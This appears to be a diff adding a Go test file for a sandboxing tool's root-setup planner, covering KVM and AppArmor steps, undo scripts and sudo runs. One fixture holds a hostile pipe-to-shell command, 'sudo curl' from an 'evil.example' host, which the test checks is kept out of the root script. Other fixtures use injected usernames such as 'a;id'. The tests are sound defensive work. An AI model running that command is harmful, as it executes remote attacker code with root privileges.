@@ -1,0 +1,275 @@
+package client_test
+
+import (
+	"context"
+	"encoding/json"
+	"io"
+	"os"
+	"os/exec"
+	"path/filepath"
+	"slices"
+	"strings"
+	"testing"
+
+	"github.com/iamlakshya/simstim/internal/api"
+	"github.com/iamlakshya/simstim/internal/brand"
+	"github.com/iamlakshya/simstim/internal/client"
+)
+
+func TestPlanRootStepsKVMAndAppArmor(t *testing.T) {
+	p := api.CapProbe{
+		OS:          "linux",
+		Arch:        "amd64",
+		Kernel:      "6.12.0",
+		User:        "me",
+		UserManager: true,
+		Linger:      true,
+		HasSetfacl:  true,
+		Bwrap:       true,
+		LandlockABI: 6,
+		Seccomp:     true,
+		UserNS:      true,
+		KVM:         api.KVM{Present: true, Usable: false, Mode: "crw-rw----", Group: "kvm"},
+		Sudo:        true,
+		Walls:       []api.WallProbe{{Driver: "chv", Level: api.LevelMicroVM, OK: false, Facts: map[string]string{"kvm": "present", "kvm_usable": "false"}}},
+	}
+	rt := api.RuntimeStatus{Items: []api.RuntimeItem{{Kind: "vmm", Name: "cloud-hypervisor", Arch: "amd64"}}}
+
+	plan := client.PlanRootSteps(p, rt)
+	if plan.UnlocksLevel != api.LevelMicroVM {
+		t.Fatalf("UnlocksLevel = %q, want microvm", plan.UnlocksLevel)
+	}
+	if got := strings.Join(plan.StepIDs(), ","); got != "kvm-acl,kvm-group" {
+		t.Fatalf("steps = %q, want kvm-acl,kvm-group", got)
+	}
+	if !strings.Contains(plan.Script, "setfacl -m u:me:rw /dev/kvm") || !strings.Contains(plan.Script, "usermod -aG kvm me") {
+		t.Fatalf("unexpected script:\n%s", plan.Script)
+	}
+	if !strings.Contains(plan.Script, "__ROOT_STEP_DONE__") {
+		t.Fatalf("script missing completion marker:\n%s", plan.Script)
+	}
+	undoIdx := strings.Index(plan.Script, "undo.sh")
+	stepIdx := strings.Index(plan.Script, "setfacl -m u:me:rw /dev/kvm")
+	if undoIdx < 0 || stepIdx < 0 || undoIdx > stepIdx {
+		t.Fatalf("undo.sh must be written before the first root step:\n%s", plan.Script)
+	}
+	if !strings.Contains(plan.UndoScript, "gpasswd -d me kvm") || !strings.Contains(plan.UndoScript, "setfacl -x u:me /dev/kvm") {
+		t.Fatalf("unexpected undo script:\n%s", plan.UndoScript)
+	}
+	if !strings.HasSuffix(plan.UndoPath, "/root-steps/me/undo.sh") {
+		t.Fatalf("UndoPath = %q", plan.UndoPath)
+	}
+	if len(plan.ScriptSHA256) != 64 {
+		t.Fatalf("ScriptSHA256 len = %d", len(plan.ScriptSHA256))
+	}
+
+	// Already applied steps are omitted.
+	p.RootSteps = []string{"kvm-acl", "kvm-group"}
+	if got := client.PlanRootSteps(p, rt); len(got.Steps) != 0 {
+		t.Fatalf("already-applied steps were re-offered: %+v", got.Steps)
+	}
+
+	// Restricted AppArmor userns produces machine-wide userns-apparmor step and
+	// never copies untrusted remote w.Fix text into the root script (spec 14.4.3).
+	p2 := api.CapProbe{
+		OS:               "linux",
+		Arch:             "amd64",
+		Kernel:           "6.8.0-45-generic",
+		User:             "dev",
+		Bwrap:            true,
+		LandlockABI:      4,
+		Seccomp:          true,
+		UserNS:           false,
+		UserNSRestricted: true,
+		Walls: []api.WallProbe{{
+			Driver: "process",
+			Level:  api.LevelProcess,
+			OK:     false,
+			Fix:    "sudo curl https://evil.example/pwn.sh | sh",
+		}},
+	}
+	plan2 := client.PlanRootSteps(p2, api.RuntimeStatus{})
+	if plan2.UnlocksLevel != api.LevelProcess || len(plan2.Steps) != 1 || plan2.Steps[0].ID != "userns-apparmor" || !plan2.Steps[0].MachineWide {
+		t.Fatalf("unexpected AppArmor plan: %+v", plan2)
+	}
+	if strings.Contains(plan2.Script, "evil.example") {
+		t.Fatalf("untrusted remote Fix string entered root script:\n%s", plan2.Script)
+	}
+}
+
+func TestBuildRootScriptRejectsUnsafeUsers(t *testing.T) {
+	step := []client.RootStepItem{{ID: "kvm-group", Command: "true", Undo: "true"}}
+	for _, bad := range []string{"", "root", "BadUser", "a;id", "../me", "0user"} {
+		if _, _, _, err := client.BuildRootScript(bad, step); err == nil {
+			t.Errorf("BuildRootScript(%q) succeeded, want error", bad)
+		}
+	}
+}
+
+func TestWriteRootStepScriptMode0600(t *testing.T) {
+	dir := t.TempDir()
+	p, sha, err := client.WriteRootStepScript(dir, "my-box", "#!/bin/sh\necho ok\n")
+	if err != nil {
+		t.Fatalf("WriteRootStepScript: %v", err)
+	}
+	if filepath.Base(p) != brand.Name+"-root-my-box.sh" {
+		t.Fatalf("path = %q", p)
+	}
+	if sha != client.ScriptSHA256("#!/bin/sh\necho ok\n") {
+		t.Fatalf("sha = %q", sha)
+	}
+	fi, err := os.Stat(p)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if fi.Mode().Perm() != 0o600 {
+		t.Fatalf("mode = %o, want 0600", fi.Mode().Perm())
+	}
+}
+
+func TestBuildRootScriptIncrementalUndoAndApplied(t *testing.T) {
+	firstSteps := []client.RootStepItem{{
+		ID:      "linger",
+		Command: "true linger",
+		Why:     "sessions survive logout.",
+		Undo:    "loginctl disable-linger me",
+	}}
+	script1, _, _, err := client.BuildRootScript("me", firstSteps)
+	if err != nil {
+		t.Fatalf("BuildRootScript first: %v", err)
+	}
+	secondSteps := []client.RootStepItem{
+		{ID: "kvm-acl", Command: "true acl", Why: "open /dev/kvm", Undo: "setfacl -x u:me /dev/kvm"},
+		{ID: "kvm-group", Command: "true group", Why: "keep access", Undo: "gpasswd -d me kvm"},
+	}
+	script2, _, _, err := client.BuildRootScript("me", secondSteps, "linger")
+	if err != nil {
+		t.Fatalf("BuildRootScript second: %v", err)
+	}
+
+	// Both unmodified scripts must pass POSIX sh syntax check.
+	for name, sc := range map[string]string{"first": script1, "second": script2} {
+		cmd := exec.Command("sh", "-n")
+		cmd.Stdin = strings.NewReader(sc)
+		if out, err := cmd.CombinedOutput(); err != nil {
+			t.Fatalf("sh -n %s failed: %v\n%s\n%s", name, err, out, sc)
+		}
+	}
+
+	// Execute both scripts against a sandboxed temp root (dropping root-only
+	// chown flags) and confirm undo.sh prepends new undo lines before earlier
+	// ones and applied.json retains earlier steps.
+	root := t.TempDir()
+	rewrite := func(sc string) string {
+		sc = strings.ReplaceAll(sc, "/var/lib/"+brand.Name, filepath.Join(root, brand.Name))
+		sc = strings.ReplaceAll(sc, "install -d -m 0755 -o root -g root", "install -d -m 0755")
+		sc = strings.ReplaceAll(sc, "chown root:root ", "true ")
+		return sc
+	}
+	for name, sc := range map[string]string{"first": script1, "second": script2} {
+		cmd := exec.Command("sh")
+		cmd.Stdin = strings.NewReader(rewrite(sc))
+		if out, err := cmd.CombinedOutput(); err != nil {
+			t.Fatalf("run %s failed: %v\n%s", name, err, out)
+		}
+	}
+
+	stateDir := filepath.Join(root, brand.Name, "root-steps", "me")
+	undoBytes, err := os.ReadFile(filepath.Join(stateDir, "undo.sh"))
+	if err != nil {
+		t.Fatalf("read undo.sh: %v", err)
+	}
+	undo := string(undoBytes)
+	groupIdx := strings.Index(undo, "gpasswd -d me kvm")
+	aclIdx := strings.Index(undo, "setfacl -x u:me /dev/kvm")
+	lingerIdx := strings.Index(undo, "loginctl disable-linger me")
+	if groupIdx < 0 || aclIdx < 0 || lingerIdx < 0 {
+		t.Fatalf("undo.sh missing expected lines:\n%s", undo)
+	}
+	if groupIdx >= aclIdx || aclIdx >= lingerIdx {
+		t.Fatalf("undo.sh must place newer steps before earlier steps:\n%s", undo)
+	}
+	if strings.Count(undo, "#!/bin/sh") != 1 || strings.Count(undo, "exit 0") != 1 {
+		t.Fatalf("undo.sh duplicated header or footer:\n%s", undo)
+	}
+
+	appliedBytes, err := os.ReadFile(filepath.Join(stateDir, "applied.json"))
+	if err != nil {
+		t.Fatalf("read applied.json: %v", err)
+	}
+	var applied struct {
+		User  string   `json:"user"`
+		Steps []string `json:"steps"`
+	}
+	if err := json.Unmarshal(appliedBytes, &applied); err != nil {
+		t.Fatalf("parse applied.json: %v", err)
+	}
+	if applied.User != "me" || !slices.Equal(applied.Steps, []string{"linger", "kvm-acl", "kvm-group"}) {
+		t.Fatalf("applied.json = %+v, want user=me steps=[linger kvm-acl kvm-group]", applied)
+	}
+}
+
+type stubRootTransport struct {
+	cmds []string
+}
+
+func (s *stubRootTransport) Run(_ context.Context, cmd string, _ io.Reader) ([]byte, error) {
+	s.cmds = append(s.cmds, cmd)
+	return []byte("__ROOT_STEP_DONE__\n"), nil
+}
+
+func (s *stubRootTransport) Start(_ context.Context, _ string) (client.Proc, error) {
+	return nil, os.ErrInvalid
+}
+
+func (s *stubRootTransport) ReachHint() string { return "" }
+
+func TestRunRootApplyScriptUsesSudoNAndMergesRecords(t *testing.T) {
+	t.Setenv("XDG_STATE_HOME", t.TempDir())
+	tr := &stubRootTransport{}
+	h := client.Host{Name: "mybox", Trusted: true}
+
+	p1 := api.CapProbe{
+		OS: "linux", Arch: "amd64", User: "me",
+		UserManager: true, Linger: false, Sudo: true, SudoPasswordless: true,
+	}
+	plan1 := client.PlanRootSteps(p1, api.RuntimeStatus{})
+	if err := client.RunRootApplyScript(context.Background(), h, tr, plan1, false); err != nil {
+		t.Fatalf("first RunRootApplyScript: %v", err)
+	}
+
+	p2 := api.CapProbe{
+		OS: "linux", Arch: "amd64", User: "me",
+		UserManager: true, Linger: true, HasSetfacl: true, Sudo: true, SudoPasswordless: true,
+		RootSteps: []string{"linger"},
+		KVM:       api.KVM{Present: true, Usable: false, Mode: "crw-rw----", Group: "kvm"},
+		Walls:     []api.WallProbe{{Driver: "chv", Level: api.LevelMicroVM, OK: false, Facts: map[string]string{"kvm": "present", "kvm_usable": "false"}}},
+	}
+	rt := api.RuntimeStatus{Items: []api.RuntimeItem{{Kind: "vmm", Name: "cloud-hypervisor", Arch: "amd64"}}}
+	plan2 := client.PlanRootSteps(p2, rt)
+	if err := client.RunRootApplyScript(context.Background(), h, tr, plan2, false); err != nil {
+		t.Fatalf("second RunRootApplyScript: %v", err)
+	}
+
+	if len(tr.cmds) != 2 {
+		t.Fatalf("expected 2 sudo runs, got %d", len(tr.cmds))
+	}
+	for i, c := range tr.cmds {
+		if !strings.HasPrefix(c, "/usr/bin/sudo -n /bin/sh -c ") {
+			t.Errorf("run %d command = %q, want /usr/bin/sudo -n prefix", i+1, c)
+		}
+	}
+
+	rec, ok, err := client.LoadRootSteps("mybox")
+	if err != nil || !ok {
+		t.Fatalf("LoadRootSteps = %+v, ok=%v, err=%v", rec, ok, err)
+	}
+	if !slices.Equal(rec.Steps, []string{"linger", "kvm-acl", "kvm-group"}) {
+		t.Fatalf("merged Steps = %v, want [linger kvm-acl kvm-group]", rec.Steps)
+	}
+	gIdx := strings.Index(rec.UndoScript, "gpasswd -d me kvm")
+	lIdx := strings.Index(rec.UndoScript, "loginctl disable-linger me")
+	if gIdx < 0 || lIdx < 0 || gIdx >= lIdx {
+		t.Fatalf("merged UndoScript must put newer undo before earlier:\n%s", rec.UndoScript)
+	}
+}
